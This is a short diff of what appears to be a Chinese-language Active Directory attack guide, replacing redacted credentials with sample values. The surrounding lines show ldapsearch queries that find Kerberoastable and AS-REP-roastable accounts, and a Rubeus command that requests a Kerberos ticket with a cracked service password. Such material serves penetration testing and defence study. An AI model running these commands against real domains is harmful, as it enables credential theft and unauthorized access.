@@ -21,7 +21,7 @@
 
 ```bash
 # 精准 LDAP 查询 — 只找高价值 SPN 账户
-ldapsearch -H ldap://DC_IP -D "<EMAIL-REDACTED>" -w "pass" \
+ldapsearch -H ldap://DC_IP -D "user@domain.com" -w "pass" \
   -b "DC=domain,DC=com" \
   "(&(objectClass=user)(servicePrincipalName=*)(adminCount=1))" \
   sAMAccountName servicePrincipalName memberOf pwdLastSet
@@ -100,7 +100,7 @@ for target in targets:
 
 ```bash
 # 方法 1: LDAP 查询（需要域凭据）
-ldapsearch -H ldap://DC_IP -D "<EMAIL-REDACTED>" -w "pass" \
+ldapsearch -H ldap://DC_IP -D "user@domain.com" -w "pass" \
   -b "DC=domain,DC=com" \
   "(&(objectClass=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))" \
   sAMAccountName
@@ -482,7 +482,7 @@ Rubeus.exe asreproast \
 # 请求 TGT（用于后续操作）
 Rubeus.exe asktgt \
   /user:svc_account \
-  /password:<REDACTED> \
+  /password:cracked_pass \
   /enctype:aes256 \
   /domain:domain.com \
   /dc:dc01.domain.com \
